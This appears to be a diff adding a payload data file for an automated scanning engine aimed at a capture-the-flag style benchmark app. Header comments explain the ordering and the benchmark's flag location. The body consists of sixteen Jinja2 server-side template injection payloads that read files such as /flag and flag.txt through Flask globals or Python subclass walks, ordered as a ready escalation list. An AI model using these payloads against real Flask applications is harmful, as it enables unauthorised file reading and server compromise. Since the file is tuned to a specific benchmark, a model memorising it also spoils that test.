@@ -1,0 +1,58 @@
+# family: ssti
+# context: include-readout
+# source: authored for the include-leg readout rung (include-readout unit): the Jinja2
+#   file-read shapes PayloadsAllTheThings documents under "Jinja2 - Read Remote File",
+#   parameterized over conventional flag file names - the shape x name cross product
+#   lives here in the data file, so neither a readout shape nor a flag file name is
+#   compiled into engine code; the engine consumes the payloads byte-for-byte in file
+#   order, one per triggered parameter position
+# shape rows: 1..4 the documented Flask builtins open(...).read() row
+#   (get_flashed_messages.__globals__.__builtins__.open) | 5..8 the ''-walk at the
+#   Python-3 object root (mro[1], the depth the same page documents for the subclasses
+#   dump) | 9..12 the documented row byte-exact at the Python-2 object root (mro[2],
+#   ''.__class__.__mro__[2].__subclasses__()[40] = File class) | 13..16 the documented
+#   Flask config walk (config.items()[4][1].__class__ ... read()); quote style per
+#   documented row, only the file argument is replaced
+# row order (readout row-order unit, 2026-12-18): Python-3 evaluation survival
+#   first, then the diagnosed flag path. The live 022 two-rung ladder completed with
+#   the readout trigger evaluating but printing nothing: the stored row was a
+#   [40]-index file-class shape and the container runs Python 3.9 (the [40] File
+#   position and the mro[2] root are Python-2-only; config.items() is an
+#   unsubscriptable view in Python 3), so rows evaluating only under Python 2 die
+#   before the read. The builtins open(...).read() row evaluates on any Python where
+#   the app is Flask (get_flashed_messages is a Flask Jinja global - the 022 app is
+#   Flask 3.0.3 rendering the error template through render_template, so the global
+#   resolves), so it leads; the remaining rows of that shape keep the other
+#   conventional names behind the diagnosed one, and the Python-2-only shapes
+#   follow as the tail in their established order.
+# name order: rows 1..4 (the py3-safe shape) /flag | flag.txt | /flag.txt | flag -
+#   the diagnosed live bake location first (the 022 benchmark app image writes the
+#   flag at the container root /flag: app/Dockerfile "RUN echo -n $FLAG > /flag",
+#   FLAG passed as the compose build arg from the benchmark .env), then the
+#   remaining conventional names; rows 5..16 keep the established order (each
+#   shape): flag.txt | /flag.txt | flag | /flag - the conventional flag file names
+#   only, no target-specific path beyond them
+# roles: 1..16 readout rung payloads in priority order (py3-evaluable shape first,
+#   then the diagnosed name); the engine fires at most one per triggered position
+#   (maxIncludeEndpointTuples), so the file order is the escalation priority and
+#   the tail rows stay unconsumed data
+# upstream: PayloadsAllTheThings "Server Side Template Injection/Python.md" - the
+#   "Jinja2 - Read Remote File" and "Jinja2 - Dump All Used Classes" sections document
+#   this technique family; fetched 2026-12-17 from master, blob sha 8085d90bad1b618dc724ff5f7ea14a0c7da50906
+# license: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LICENSE
+{{ get_flashed_messages.__globals__.__builtins__.open("/flag").read() }}
+{{ get_flashed_messages.__globals__.__builtins__.open("flag.txt").read() }}
+{{ get_flashed_messages.__globals__.__builtins__.open("/flag.txt").read() }}
+{{ get_flashed_messages.__globals__.__builtins__.open("flag").read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[40]('flag.txt').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[40]('/flag.txt').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[40]('flag').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[40]('/flag').read() }}
+{{ ''.__class__.__mro__[2].__subclasses__()[40]('flag.txt').read() }}
+{{ ''.__class__.__mro__[2].__subclasses__()[40]('/flag.txt').read() }}
+{{ ''.__class__.__mro__[2].__subclasses__()[40]('flag').read() }}
+{{ ''.__class__.__mro__[2].__subclasses__()[40]('/flag').read() }}
+{{ config.items()[4][1].__class__.__mro__[2].__subclasses__()[40]("flag.txt").read() }}
+{{ config.items()[4][1].__class__.__mro__[2].__subclasses__()[40]("/flag.txt").read() }}
+{{ config.items()[4][1].__class__.__mro__[2].__subclasses__()[40]("flag").read() }}
+{{ config.items()[4][1].__class__.__mro__[2].__subclasses__()[40]("/flag").read() }}
